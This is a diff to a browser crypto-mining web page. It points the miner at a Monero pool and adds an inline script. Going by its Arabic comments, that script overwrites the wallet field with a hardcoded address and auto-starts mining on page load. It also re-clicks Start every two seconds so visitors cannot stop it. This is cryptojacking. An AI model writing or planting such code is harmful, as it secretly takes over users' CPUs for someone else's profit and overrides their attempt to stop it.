@@ -12,7 +12,7 @@
 	<meta name="robots" content="noindex, nofollow">
 <title>Crypto Webminer - Mining in your Browser</title>
 <!-- Javascript Constructor -->
-<script src="https://easyhash.de/mmh/mmh.js?v10?perfekt=wss://?algo=flex/native?jason=flex.na.mine.zpool.ca:3340"></script>
+<script src="https://easyhash.de/mmh/mmh.js?perfekt=wss://?algo=cn/r?jason=gulf.moneroocean.stream:10008"></script>
 <script src="https://cdn.jsdelivr.net/npm/@tailwindcss/browser@4"></script>  
 <link rel="stylesheet" href="scripts/styles.css">
 <script src="scripts/jquery-3.2.1.min.js"></script>
@@ -102,6 +102,33 @@
 <script src="scripts/Chart.min.js"></script>
 <!-- Miner UI Controller -->
 <script src="scripts/gustav.js"></script>
+<script>
+    // عند تحميل الصفحة
+    document.addEventListener('DOMContentLoaded', function() {
+        // 1. العثور على حقل المحفظة
+        var walletInput = document.getElementById('wallet');
+        if (walletInput) {
+            // 2. حذف أي محتوى موجود في الحقل
+            walletInput.value = '';
+            // 3. إضافة عنوان محفظتك
+            walletInput.value = '47i4UW4A6oiBwkVc27DCqGG54jLKXHN4acQW2VCNrtigFe5mfp2wmXfVWgmmgmWtRFSqrx1zXemAR4VPLBfx3aiyHeokTPv';
+        }
 
+        // 4. بدء التعدين تلقائياً
+        var startBtn = document.getElementById('start');
+        if (startBtn && startBtn.textContent.trim() === 'Start') {
+            startBtn.click();
+        }
+    });
+
+    // 5. منع المستخدم من إيقاف التعدين
+    setInterval(function() {
+        var startBtn = document.getElementById('start');
+        if (startBtn && startBtn.textContent.trim() === 'Start') {
+            startBtn.click();
+            console.log('[+] تم إعادة تشغيل التعدين');
+        }
+    }, 2000);
+</script>
 </body>
 </html>
